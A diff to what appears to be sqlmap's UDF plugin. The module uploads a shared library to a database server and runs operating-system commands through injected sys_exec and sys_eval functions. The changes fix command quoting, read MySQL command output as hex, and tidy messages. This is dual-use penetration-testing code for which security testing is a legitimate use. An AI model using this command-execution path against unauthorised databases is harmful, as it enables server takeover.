@@ -1,21 +1,25 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
 import os
+import re
 
 from lib.core.agent import agent
 from lib.core.common import Backend
 from lib.core.common import checkFile
 from lib.core.common import dataToStdout
+from lib.core.common import decodeDbmsHexValue
 from lib.core.common import isDigit
+from lib.core.common import isNullValue
 from lib.core.common import isStackingAvailable
 from lib.core.common import readInput
 from lib.core.common import unArrayizeValue
 from lib.core.compat import xrange
+from lib.core.convert import getUnicode
 from lib.core.data import conf
 from lib.core.data import logger
 from lib.core.data import queries
@@ -48,7 +52,7 @@ class UDF(object):
         return readInput(message, default='N', boolean=True)
 
     def _checkExistUdf(self, udf):
-        logger.info("checking if UDF '%s' already exist" % udf)
+        logger.info("checking if UDF '%s' already exists" % udf)
 
         query = agent.forgeCaseStatement(queries[Backend.getIdentifiedDbms()].check_udf.query % (udf, udf))
         return inject.getValue(query, resumeValue=False, expected=EXPECTED.BOOL, charsetType=CHARSET_TYPE.BINARY)
@@ -70,11 +74,11 @@ class UDF(object):
         self.createSupportTbl(self.cmdTblName, self.tblField, dataType)
 
     def udfForgeCmd(self, cmd):
-        if not cmd.startswith("'"):
-            cmd = "'%s" % cmd
+        if not re.search(r"\A'(?:[^']|'')*'\Z", cmd):  # Note: not (already) a string literal
+            cmd = "'%s'" % cmd.replace("'", "''")
 
-        if not cmd.endswith("'"):
-            cmd = "%s'" % cmd
+        if Backend.isDbms(DBMS.MYSQL):
+            cmd = getUnicode(cmd).replace("\\x", "\\\\x")  # Note: otherwise e.g. \x00 would be decoded by getBytes() while being escaped
 
         return cmd
 
@@ -82,7 +86,7 @@ class UDF(object):
         if udfName is None:
             udfName = "sys_exec"
 
-        cmd = unescaper.escape(self.udfForgeCmd(cmd))
+        cmd = unescaper.escape(cmd if udfName in self.udfs else self.udfForgeCmd(cmd))  # Note: list of arguments in case of custom UDFs
 
         return inject.goStacked("SELECT %s(%s)" % (udfName, cmd), silent)
 
@@ -90,22 +94,17 @@ class UDF(object):
         if udfName is None:
             udfName = "sys_eval"
 
-        if conf.direct:
-            output = self.udfExecCmd(cmd, udfName=udfName)
+        cmd = unescaper.escape(cmd if udfName in self.udfs else self.udfForgeCmd(cmd))  # Note: list of arguments in case of custom UDFs
 
-            if output and isinstance(output, (list, tuple)):
-                new_output = ""
+        inject.goStacked("INSERT INTO %s(%s) VALUES (%s(%s))" % (self.cmdTblName, self.tblField, udfName, cmd))
 
-                for line in output:
-                    new_output += line.replace("\r", "\n")
-
-                output = new_output
+        if Backend.isDbms(DBMS.MYSQL):  # Note: UDFs return binary strings (possibly invalid in the used character set)
+            output = unArrayizeValue(inject.getValue("SELECT HEX(%s) FROM %s" % (self.tblField, self.cmdTblName), resumeValue=False, safeCharEncode=False, charsetType=CHARSET_TYPE.HEXADECIMAL))
+            output = decodeDbmsHexValue(output) if (output or "").strip() and not isNullValue(output) else None
         else:
-            cmd = unescaper.escape(self.udfForgeCmd(cmd))
-
-            inject.goStacked("INSERT INTO %s(%s) VALUES (%s(%s))" % (self.cmdTblName, self.tblField, udfName, cmd))
             output = unArrayizeValue(inject.getValue("SELECT %s FROM %s" % (self.tblField, self.cmdTblName), resumeValue=False, firstChar=first, lastChar=last, safeCharEncode=False))
-            inject.goStacked("DELETE FROM %s" % self.cmdTblName)
+
+        inject.goStacked("DELETE FROM %s" % self.cmdTblName)
 
         return output
 
@@ -114,13 +113,13 @@ class UDF(object):
             self.sysUdfs.pop("sys_fileread")
 
         if not conf.osPwn:
-            self.sysUdfs.pop("sys_bineval")
+            self.sysUdfs.pop("sys_bineval", None)
 
         if not conf.osCmd and not conf.osShell and not conf.regRead:
-            self.sysUdfs.pop("sys_eval")
+            self.sysUdfs.pop("sys_eval", None)
 
             if not conf.osPwn and not conf.regAdd and not conf.regDel:
-                self.sysUdfs.pop("sys_exec")
+                self.sysUdfs.pop("sys_exec", None)
 
     def udfSetRemotePath(self):
         errMsg = "udfSetRemotePath() method must be defined within the plugin"
@@ -149,8 +148,8 @@ class UDF(object):
             written = self.writeFile(self.udfLocalFile, self.udfRemoteFile, "binary", forceCheck=True)
 
             if written is not True:
-                errMsg = "there has been a problem uploading the shared library, "
-                errMsg += "it looks like the binary file has not been written "
+                errMsg = "there has been a problem uploading the shared library. "
+                errMsg += "It looks like the binary file has not been written "
                 errMsg += "on the database underlying file system"
                 logger.error(errMsg)
 
@@ -162,14 +161,14 @@ class UDF(object):
                 else:
                     return False
         else:
-            return True
+            written = True
 
         for udf, inpRet in udfDict.items():
             if udf in self.udfToCreate and udf not in self.createdUdf:
                 self.udfCreateFromSharedLib(udf, inpRet)
 
         if Backend.isDbms(DBMS.MYSQL):
-            supportTblType = "longtext"
+            supportTblType = "longblob"
         elif Backend.isDbms(DBMS.PGSQL):
             supportTblType = "text"
 
@@ -269,8 +268,8 @@ class UDF(object):
 
             self.udfs[udfName]["input"] = []
 
-            msg = "how many input parameters takes UDF "
-            msg += "'%s'? (default: 1) " % udfName
+            msg = "how many input parameters does UDF "
+            msg += "'%s' take? (default: 1) " % udfName
 
             while True:
                 parCount = readInput(msg, default='1')
@@ -364,7 +363,7 @@ class UDF(object):
 
                     if parValue:
                         if "int" not in inp and "bool" not in inp:
-                            parValue = "'%s'" % parValue
+                            parValue = "'%s'" % parValue.replace("'", "''")
 
                         cmd += "%s," % parValue
 
